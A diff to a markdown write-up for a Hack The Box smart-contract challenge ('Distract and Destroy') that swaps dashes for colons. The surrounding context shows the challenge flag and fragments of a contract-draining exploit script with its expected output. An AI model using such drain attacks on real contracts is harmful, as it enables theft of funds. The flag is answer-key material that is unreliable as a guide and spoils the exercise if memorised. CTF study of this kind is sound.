@@ -1,4 +1,4 @@
-# Distract and Destroy — Proof of Concept
+# Distract and Destroy :  Proof of Concept
 
 ## Flag
 `HTB{tx.0r1gin_c4n_74k3_d0wn_4_m0n5732}`
@@ -89,7 +89,7 @@ send(LOOT_SEL + '0'*0, to=TARGET, gas=100000)
 bal = w3.eth.get_balance(TARGET)
 print(f"Creature balance after loot = {bal}")
 assert bal == 0, "contract not drained"
-print("SOLVED — fetch flag at GET /flag")
+print("SOLVED :  fetch flag at GET /flag")
 ```
 
 ## Expected output
@@ -99,7 +99,7 @@ Attacker deployed at 0xC8d7815F1705c101144ffD8C7650FB3350130009
 attack(1000) triggered from contract
 lifePoints = 0
 Creature balance after loot = 0
-SOLVED — fetch flag at GET /flag
+SOLVED :  fetch flag at GET /flag
 ```
 
 ## Retrieving the flag
